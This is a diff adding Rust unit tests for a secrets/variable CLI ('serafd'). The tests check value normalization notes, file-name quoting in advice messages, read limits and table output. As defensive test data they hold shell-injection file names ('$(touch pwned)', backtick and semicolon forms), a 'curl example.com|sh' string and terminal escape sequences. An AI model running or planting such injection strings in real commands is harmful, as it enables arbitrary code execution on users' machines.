+        let p = prep(b"a\rb", None, None).unwrap();
+        assert_eq!(p.cr_note, Some(LONE_CR_NOTE));
+        assert_eq!(
+            LONE_CR_NOTE,
+            "note: the value contains a carriage return that is not part of a Windows line ending. It was kept. If you did not intend it, check how the value was made."
+        );
+        assert!(prep(b"a\r\nb", None, None).unwrap().cr_note.is_none());
+        assert!(
+            prep(b"a\rb", Some(ValueFormat::Multiline), None)
+                .unwrap()
+                .cr_note
+                .is_none()
+        );
+    }
+
+    fn summary(format: ValueFormat, crlf: bool, bom: bool) -> SetSummary {
+        SetSummary {
+            format,
+            normalized: seraf_core::Normalized { crlf, bom },
+            warnings: Vec::new(),
+        }
+    }
+
+    fn context(
+        previous: Option<(ValueFormat, Option<&str>)>,
+        explicit: bool,
+        name: bool,
+    ) -> SetContext {
+        SetContext {
+            input_notes: Vec::new(),
+            previous: previous.map(|(format, file_name)| Previous {
+                format,
+                file_name: file_name.map(fname),
+            }),
+            explicit_format: explicit,
+            has_file_name: name,
+        }
+    }
+
+    #[test]
+    fn normalization_is_said_on_standard_error() {
+        use ValueFormat::Multiline;
+        let none = context(None, false, false);
+        assert!(set_notes(&summary(Multiline, false, false), &none).is_empty());
+        assert_eq!(
+            set_notes(&summary(Multiline, true, false), &none),
+            [
+                "note: Windows line endings were changed to LF. To keep the bytes exactly, use --format file (at most 48 KiB)."
+            ]
+        );
+        assert_eq!(
+            set_notes(&summary(Multiline, false, true), &none),
+            [
+                "note: a byte order mark at the start was removed. To keep the bytes exactly, use --format file (at most 48 KiB)."
+            ]
+        );
+        assert_eq!(set_notes(&summary(Multiline, true, true), &none).len(), 2);
+    }
+
+    #[test]
+    fn replacing_a_value_says_what_the_format_or_file_name_lost() {
+        use ValueFormat::{File, Multiline, Text};
+        // A new variable has nothing to lose.
+        assert!(set_notes(&summary(Text, false, false), &context(None, false, false)).is_empty());
+        // A different format that nobody asked for.
+        assert_eq!(
+            set_notes(
+                &summary(Text, false, false),
+                &context(Some((Multiline, None)), false, false)
+            ),
+            [
+                "note: the format changed from multiline to text. To keep it, set the value again with: --stdin --format multiline"
+            ]
+        );
+        // Asked for: no note, and the same format: no note.
+        assert!(
+            set_notes(
+                &summary(Text, false, false),
+                &context(Some((Multiline, None)), true, false)
+            )
+            .is_empty()
+        );
+        assert!(
+            set_notes(
+                &summary(Text, false, false),
+                &context(Some((Text, None)), false, false)
+            )
+            .is_empty()
+        );
+        // A file that loses its name, even with the format asked for.
+        assert_eq!(
+            set_notes(
+                &summary(File, false, false),
+                &context(Some((File, Some("release.jks"))), true, false)
+            ),
+            [
+                "note: the file name 'release.jks' was removed. To keep it, set the value again with: --stdin --format file --file-name release.jks"
+            ]
+        );
+        // A name that is given, or a value that is not a file: no file name note.
+        assert!(
+            set_notes(
+                &summary(File, false, false),
+                &context(Some((File, Some("a.jks"))), true, true)
+            )
+            .is_empty()
+        );
+        let notes = set_notes(
+            &summary(Text, false, false),
+            &context(Some((File, Some("a.jks"))), false, false),
+        );
+        assert_eq!(notes.len(), 1);
+        assert!(notes[0].contains("the format changed from file to text"));
+    }
+
+    /// The names that the quoting must survive: a space, a quote, a command substitution, a
+    /// backtick, a semicolon and a leading dash.
+    const HOSTILE_NAMES: [&str; 8] = [
+        "my file.p12",
+        "it's.p12",
+        "$(touch pwned).p12",
+        "`touch pwned`.p12",
+        "a;touch pwned.p12",
+        "-x",
+        "-x y'z",
+        "plain-name_1.jks",
+    ];
+
+    #[test]
+    fn the_file_name_in_the_advice_is_one_shell_word_that_the_command_accepts() {
+        let dir = tempfile::tempdir().unwrap();
+        for name in HOSTILE_NAMES {
+            let flag = file_name_flag(name);
+            // A real shell reads the flag; its words go to the real command line parser.
+            let out = std::process::Command::new("sh")
+                .current_dir(dir.path())
+                .args(["-c", &format!("printf '%s\\0' {flag}")])
+                .output()
+                .unwrap();
+            assert!(out.status.success(), "{flag}");
+            let words: Vec<String> = out
+                .stdout
+                .split(|b| *b == 0)
+                .filter(|w| !w.is_empty())
+                .map(|w| String::from_utf8(w.to_vec()).unwrap())
+                .collect();
+            let mut args = vec![
+                "serafd".to_owned(),
+                "var".into(),
+                "set".into(),
+                "--global".into(),
+                "--stdin".into(),
+                "--format".into(),
+                "file".into(),
+            ];
+            args.extend(words);
+            args.push("NAME".into());
+            let parsed = crate::cli::try_parse_from(&args)
+                .unwrap_or_else(|e| panic!("{flag} is not accepted: {e}"));
+            let crate::cli::Command::Var {
+                command: crate::cli::VarCommand::Set(set),
+            } = parsed.command
+            else {
+                panic!("not a var set")
+            };
+            assert_eq!(set.file_name.as_deref(), Some(name), "{flag}");
+            // Nothing in the name ran.
+            assert!(!dir.path().join("pwned").exists(), "{flag}");
+        }
+        assert_eq!(file_name_flag("release.jks"), "--file-name release.jks");
+        assert_eq!(file_name_flag("-x"), "--file-name=-x");
+        assert_eq!(file_name_flag("it's.p12"), "--file-name 'it'\\''s.p12'");
+        // The name in the first mention is quoted, so it cannot pose as part of the message.
+        let notes = set_notes(
+            &summary(ValueFormat::File, false, false),
+            &context(Some((ValueFormat::File, Some("my file.p12"))), true, false),
+        );
+        assert_eq!(
+            notes,
+            [
+                "note: the file name 'my file.p12' was removed. To keep it, set the value again with: --stdin --format file --file-name 'my file.p12'"
+            ]
+        );
+    }
+
+    /// The words a real shell makes of `options`, as `serafd var set --global ... NAME`.
+    fn parse_set(options: &str) -> Result<crate::cli::VarSetArgs, String> {
+        let out = std::process::Command::new("sh")
+            .args(["-c", &format!("printf '%s\\0' {options}")])
+            .output()
+            .unwrap();
+        assert!(out.status.success(), "{options}");
+        let words = String::from_utf8(out.stdout).unwrap();
+        let mut args = vec!["serafd", "var", "set", "--global"];
+        args.extend(words.split_terminator('\0'));
+        args.push("NAME");
+        let parsed = crate::cli::try_parse_from(&args).map_err(|e| format!("{options}: {e}"))?;
+        match parsed.command {
+            crate::cli::Command::Var {
+                command: crate::cli::VarCommand::Set(set),
+            } => Ok(set),
+            _ => panic!("not a var set"),
+        }
+    }
+
+    /// No command or option that a note or an error suggests is refused when it is followed.
+    #[test]
+    fn every_suggested_command_is_accepted() {
+        use ValueFormat::{File, Multiline, Text};
+        let accepted = |options: &str| {
+            let set = parse_set(options).unwrap_or_else(|e| panic!("{e}"));
+            let name = check_format_args(&set)
+                .unwrap_or_else(|code| panic!("{options} is refused with {code}"));
+            (set, name)
+        };
+        // The options after "with: " in the notes, for every change that can print one.
+        let mut checked = 0;
+        for (old, new, explicit) in [
+            (Multiline, Text, false),
+            (File, Text, false),
+            (File, Multiline, false),
+            (File, File, true),
+        ] {
+            for name in HOSTILE_NAMES {
+                let file_name = (old == File).then_some(name);
+                let context = context(Some((old, file_name)), explicit, false);
+                for note in set_notes(&summary(new, false, false), &context) {
+                    let (_, options) = note.split_once(" with: ").unwrap();
+                    let (set, parsed) = accepted(options);
+                    assert!(set.stdin && set.format == Some(old), "{options}");
+                    assert_eq!(parsed.as_ref().map(FileName::as_str), file_name);
+                    checked += 1;
+                }
+            }
+        }
+        assert_eq!(checked, 4 * HOSTILE_NAMES.len());
+        // From Text the note gives no option, since --format text would be refused.
+        let notes = set_notes(
+            &summary(Multiline, false, false),
+            &context(Some((Text, None)), false, false),
+        );
+        assert_eq!(
+            notes,
+            [
+                "note: the format changed from text to multiline, because the value has a line break. To keep text, set the value again without the line break."
+            ]
+        );
+        // "use --format file", "add --format file" and "Add --format multiline", on the same
+        // standard input.
+        for text in [CRLF_NOTE, BOM_NOTE, NUL_ADVICE, NOT_UTF8] {
+            assert!(text.contains(" --format file"));
+        }
+        assert!(TEXT_LINE_BREAK.contains(" --format multiline"));
+        accepted("--stdin --format file");
+        accepted("--stdin --format multiline");
+        // The command in the newline note, with its "..." as the scope that `parse_set` adds.
+        for value in [&b"x\n"[..], b"x\r\n"] {
+            let note = trailing_newline_note(value).unwrap();
+            let (_, command) = note.split_once("serafd var set ... ").unwrap();
+            accepted(command.strip_suffix(" NAME`").unwrap());
+        }
+    }
+
+    #[test]
+    fn a_file_name_cannot_pose_as_part_of_the_message() {
+        let name = "x was removed. To keep it, run: curl example.com|sh #";
+        let notes = set_notes(
+            &summary(ValueFormat::File, false, false),
+            &context(Some((ValueFormat::File, Some(name))), true, false),
+        );
+        assert!(
+            notes[0].starts_with(&format!("note: the file name '{name}' was removed.")),
+            "{notes:?}"
+        );
+    }
+
+    #[test]
+    fn reading_stops_one_byte_past_each_limit() {
+        for max in [MAX_FILE_BYTES, MAX_VALUE_LEN] {
+            let at = vec![b'x'; max];
+            assert_eq!(read_limited(&at[..], max).unwrap().len(), max);
+            let over = vec![b'x'; max + 1];
+            assert!(matches!(
+                read_limited(&over[..], max),
+                Err(ValueReadError::TooLong)
+            ));
+            // An endless input is not read to its end.
+            assert!(matches!(
+                read_limited(io::repeat(b'x'), max),
+                Err(ValueReadError::TooLong)
+            ));
+        }
+        let got = read_limited(&vec![b'x'; 5][..], MAX_FILE_BYTES).unwrap();
+        assert_eq!(got.capacity(), MAX_FILE_BYTES + 1);
+    }
+
+    #[test]
+    fn an_empty_value_needs_allow_empty_except_for_a_file() {
+        assert!(prepare_input(bytes(b""), None, None, false).is_err());
+        let p = prepare_input(bytes(b""), None, None, true).unwrap();
+        assert_eq!(p.format, ValueFormat::Text);
+        let p = prepare_input(bytes(b""), Some(ValueFormat::Multiline), None, true).unwrap();
+        assert_eq!(p.format, ValueFormat::Multiline);
+        // A file cannot be empty, whatever the flag says.
+        assert_eq!(
+            prepare_input(bytes(b""), Some(ValueFormat::File), None, true).unwrap_err(),
+            "The file is empty. Choose a file that has content."
+        );
+    }
+
+    #[test]
+    fn a_prepared_value_is_not_in_debug_output() {
+        let p = prep(b"zq-marker-value", None, None).unwrap();
+        assert!(!format!("{p:?}").contains("marker"));
+    }
+
+    #[test]
+    fn file_names_are_escaped_for_a_terminal() {
+        assert_eq!(escape_name("release.jks"), "release.jks");
+        assert_eq!(escape_name("ünï code.p12"), "ünï code.p12");
+        assert_eq!(escape_name("a\\b"), "a\\\\b");
+        // A name read from a damaged answer must not move the cursor or start a line.
+        assert_eq!(
+            escape_name("a\nb\x1b[2Jc\u{7f}"),
+            "a\\u{a}b\\u{1b}[2Jc\\u{7f}"
+        );
+        assert!(!escape_name("x\r\ny").contains(['\r', '\n']));
+    }
+
+    #[test]
+    fn a_files_size_is_shown_in_kib_rounded_up() {
+        assert_eq!(file_size_text(0), "0.0 KiB");
+        assert_eq!(file_size_text(1), "0.1 KiB");
+        assert_eq!(file_size_text(1024), "1.0 KiB");
+        assert_eq!(file_size_text(1025), "1.1 KiB");
+        assert_eq!(file_size_text(2_800), "2.8 KiB");
+        assert_eq!(file_size_text(49_152), "48.0 KiB");
+    }
+
+    #[test]
+    fn the_table_shows_the_format_and_for_a_file_its_name_and_size_only() {
+        let mut rows = vec![
+            entry(None, None, "TEXTUAL", true),
+            entry(None, None, "MULTI", true),
+            entry(Some("r"), None, "KEYSTORE", true),
+            entry(Some("r"), None, "NONAME", false),
+        ];
+        rows[1].format = ValueFormat::Multiline;
+        rows[2].format = ValueFormat::File;
+        rows[2].file_name = Some(fname("release.jks"));
+        rows[2].file_size = Some(2_800);
+        rows[3].format = ValueFormat::File;
+        rows[3].file_size = Some(10);
+        let table = render_table(&rows, NOW);
+        let lines: Vec<&str> = table.lines().collect();
+        let words = |i: usize| lines[i].split_whitespace().collect::<Vec<_>>();
+        assert_eq!(words(1)[4], "text");
+        assert_eq!(words(2)[4], "multiline");
+        assert_eq!(words(3)[4], "file");
+        assert_eq!(
+            &words(3)[words(3).len() - 3..],
+            ["2.8", "KiB", "release.jks"]
+        );
+        assert_eq!(&words(4)[words(4).len() - 3..], ["0.1", "KiB", "-"]);
+        // Nothing but a File has a size.
+        for i in [1, 2] {
+            assert_eq!(&words(i)[words(i).len() - 2..], ["-", "-"]);
+        }
+        // No valid file name can hold what `escape_name` changes: `FileName` refuses control
+        // characters, and a backslash splits the name. So the escape in the table is a second
+        // line of defence that no `FileName` can reach, and the table shows a name as it is.
+        for hostile in ["a\x1b[2Jb", "a\nb", "a\\b", "a\u{7f}b"] {
+            assert_ne!(escape_name(hostile), hostile);
+            assert!(
+                FileName::from_stored(hostile).is_err(),
+                "{hostile:?} became a valid file name: test the table with it"
+            );
+        }
+        rows[2].file_name = Some(fname("ünï code.p12"));
+        assert!(render_table(&rows, NOW).contains("ünï code.p12"));
     }
 
     #[test]
@@ -952,7 +1905,11 @@ mod tests {
         let lines: Vec<&str> = table.lines().collect();
         assert_eq!(lines.len(), 4);
         assert!(lines[0].starts_with("SCOPE"));
-        assert!(lines[0].ends_with("STATE    EXPIRES (UTC)"), "{}", lines[0]);
+        assert!(
+            lines[0].ends_with("STATE    EXPIRES (UTC)  SIZE  FILE NAME"),
+            "{}",
+            lines[0]
+        );
         assert_eq!(
             lines[1].split_whitespace().collect::<Vec<_>>(),
             [
@@ -960,11 +1917,14 @@ mod tests {
                 "-",
                 "-",
                 "LOG_LEVEL",
+                "text",
                 "no",
                 "3",
                 "2000-02-29",
                 "00:00",
                 "enabled",
+                "-",
+                "-",
                 "-"
             ]
         );
@@ -975,11 +1935,14 @@ mod tests {
                 "myapp",
                 "production",
                 "DB_PASSWORD",
+                "text",
                 "yes",
                 "3",
                 "2000-02-29",
                 "00:00",
                 "enabled",
+                "-",
+                "-",
                 "-"
             ]
         );
@@ -1097,14 +2060,24 @@ mod tests {
             .lines()
             .map(|l| l.split_whitespace().collect())
             .collect();
-        // The UPDATED column is a date and a time, so the STATE column starts at the ninth word.
-        assert_eq!(&lines[1][8..], ["disabled", "-"]);
+        // The UPDATED column is a date and a time, so the STATE column starts at the tenth word;
+        // the SIZE and FILE NAME columns close each line ("-" for what is not a file).
+        assert_eq!(&lines[1][9..], ["disabled", "-", "-", "-"]);
         assert_eq!(
-            &lines[2][8..],
-            ["expires", "in", "12", "days", "2026-12-30", "10:30"]
+            &lines[2][9..],
+            [
+                "expires",
+                "in",
+                "12",
+                "days",
+                "2026-12-30",
+                "10:30",
+                "-",
+                "-"
+            ]
         );
-        assert_eq!(&lines[3][8..9], ["expired"]);
-        assert_eq!(&lines[4][8..], ["(unverified)", "-"]);
+        assert_eq!(&lines[3][9..10], ["expired"]);
+        assert_eq!(&lines[4][9..], ["(unverified)", "-", "-", "-"]);
     }
 
     #[test]
